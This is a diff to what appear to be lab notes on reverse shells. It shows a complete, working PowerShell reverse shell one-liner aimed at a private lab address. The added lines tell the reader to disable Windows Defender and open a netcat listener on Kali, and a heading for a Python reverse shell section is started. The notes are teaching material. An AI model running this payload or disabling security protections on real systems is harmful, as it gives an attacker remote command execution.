@@ -45,4 +45,10 @@ We were given this code, which creates a NetCat server on Powershell:
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.138','4449'); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; while(($i = $stream.Read($bytes, 0, $bytes.length)) -ne 0){;$data= (New-Object -TypeName System.Text.ASCIIENcoding).GetString($bytes,0,$i);$sendback = (iex $data 2>&1 | Out-String);$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"
 ```
 
-Windows Defender will block this by default, so we need to disable it by going to **Windows Security**.
+Windows Defender will block this by default, so we need to disable it by going to **Windows Security**. Once it is turned off we can run the script via the command line and start the listener on Kali with `nc -nlv -p 4449`. These steps look like this: 
+
+![image](https://user-images.githubusercontent.com/31737046/138907864-8f33a1dd-072d-451c-a524-bb656b7942d1.png)
+![image](https://user-images.githubusercontent.com/31737046/138907620-c5867719-eb0a-47cc-a5ac-bb49416b4ba1.png)
+
+## Python Reverse Shell
+
